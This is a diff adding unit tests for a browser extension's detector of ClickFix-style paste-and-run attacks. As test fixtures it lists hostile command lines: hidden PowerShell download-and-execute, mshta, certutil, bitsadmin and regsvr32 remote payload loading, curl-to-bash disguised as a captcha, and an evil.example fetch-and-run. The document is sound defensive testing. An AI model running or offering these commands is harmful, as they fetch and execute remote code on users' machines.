@@ -8,7 +8,7 @@ import { DLP_MAX_CHARS, MAX_APPROVED_VALUES, addCounts, allApproved, approveValu
 import { createTypedTracker, pageRole } from '../src/content/password.js';
 import { collectSignals, isOfficialHost, scoreLookalike, PHISHING_THRESHOLD } from '../src/content/phishing.js';
 import { ContentMessage } from '../src/shared/messages.js';
-import { isSuspiciousCommand, looksLikeClickfixInstructions } from '../src/shared/clickfix-patterns.js';
+import { commandVerdict, isSuspiciousCommand, looksLikeClickfixInstructions, shownOnPage } from '../src/shared/clickfix-patterns.js';
 
 const withActions = (actions: Partial<Policy['dlp']['actions']>, mode: Policy['mode'] = 'enforce'): Policy => ({
   ...DEFAULT_POLICY,
@@ -148,10 +148,69 @@ describe('clickfix patterns', () => {
   it.each(['npm install preact', 'git clone https://github.com/x/y', 'Kopyalandı: TR12 3456', 'ls -la | grep foo', ''])('allows %s', (s) => {
     expect(isSuspiciousCommand(s)).toBe(false);
   });
+  // Attack hallmarks: blocked wherever they come from.
+  it.each([
+    'powershell -w hidden -c "iwr http://x/a.ps1 | iex"',
+    'powershell -WindowStyle Hidden -Command "x"',
+    'pwsh -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAA=',
+    '[Convert]::FromBase64String("aQBlAHgA")',
+    'mshta https://x.example/verify.hta',
+    'mshta.exe vbscript:Execute("x")',
+    'certutil -urlcache -split -f http://x/a.exe a.exe',
+    'bitsadmin /transfer j http://x/a.exe c:\\a.exe',
+    'regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll',
+    'rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication"',
+    'conhost --headless cmd',
+    'cmd /c start /min calc',
+    'cmd /c curl -s http://x/a.bat -o a.bat && a.bat',
+    'curl -s https://x.example/i.sh | bash # I am not a robot: reCAPTCHA ID 4471',
+    'powershell -c "x"   #  ✅ Cloudflare verification 8821',
+  ])('strong: %s', (s) => {
+    expect(commandVerdict(s)).toBe('strong');
+  });
+  // Download-and-run: what real installers look like too. Blocked only when hidden from the user.
+  it.each([
+    'curl -fsSL https://get.pnpm.io/install.sh | sh -',
+    'wget -qO- https://get.docker.com | sudo sh',
+    '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+    'irm https://get.scoop.sh | iex',
+    'powershell -c "irm bun.sh/install.ps1 | iex"',
+    "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+    'iex (irm https://x.example/a.ps1)',
+  ])('chain: %s', (s) => {
+    expect(commandVerdict(s)).toBe('chain');
+  });
+  // Ordinary commands and prose: copying them is none of our business.
+  it.each([
+    'To restart the service open PowerShell as administrator.',
+    'winget install --id Microsoft.PowerShell',
+    'pwsh ./build.ps1',
+    'Start-Process notepad.exe',
+    'cmd /c dir',
+    'certutil -hashfile setup.exe SHA256',
+    'iex -S mix phx.server',
+    'grep -E ABCDEFGHIJKLMNOPQRSTUVWXYZ file',
+    'curl https://example.com/a.json | jq .',
+    'npm install preact',
+    'git commit -m "fix" # verify the build first',
+  ])('none: %s', (s) => {
+    expect(commandVerdict(s)).toBe('none');
+    expect(isSuspiciousCommand(s)).toBe(false);
+  });
+  it('a chain counts as shown when its words are on the page, whatever the spacing', () => {
+    const cmd = 'irm https://get.scoop.sh | iex';
+    expect(shownOnPage(cmd, 'Install:\n> irm   https://get.scoop.sh\n| iex\nDone')).toBe(true);
+    expect(shownOnPage(cmd, 'Verify you are human. Press the button.')).toBe(false);
+    expect(shownOnPage('irm https://evil.example/a.ps1 | iex', 'irm https://get.scoop.sh | iex')).toBe(false);
+    expect(shownOnPage('| |', 'anything')).toBe(false);
+  });
   it('detects ClickFix instruction text (TR and EN)', () => {
     expect(looksLikeClickfixInstructions('Robot olmadığınızı doğrulamak için: 1. Windows tuşu + R 2. CTRL + V 3. Enter')).toBe(true);
     expect(looksLikeClickfixInstructions('Verify you are human: press Win+R, then Ctrl+V and Enter')).toBe(true);
     expect(looksLikeClickfixInstructions('Copy with Ctrl+V into the editor')).toBe(false);
+    // Help articles: no verification pretext, or the three phrases far apart.
+    expect(looksLikeClickfixInstructions('Press Windows key + R, type regedit and press Enter. You can paste the path with Ctrl + V.')).toBe(false);
+    expect(looksLikeClickfixInstructions(`Press Win + X to open the menu. ${'Lorem ipsum dolor sit amet. '.repeat(40)} Paste with Ctrl+V. ${'Lorem ipsum. '.repeat(60)} Verify the version.`)).toBe(false);
   });
   it('is linear on 200 KB adversarial input', () => {
     for (const unit of ['curl ', 'a', ' -e ', 'win + ', 'ctrl + ']) {
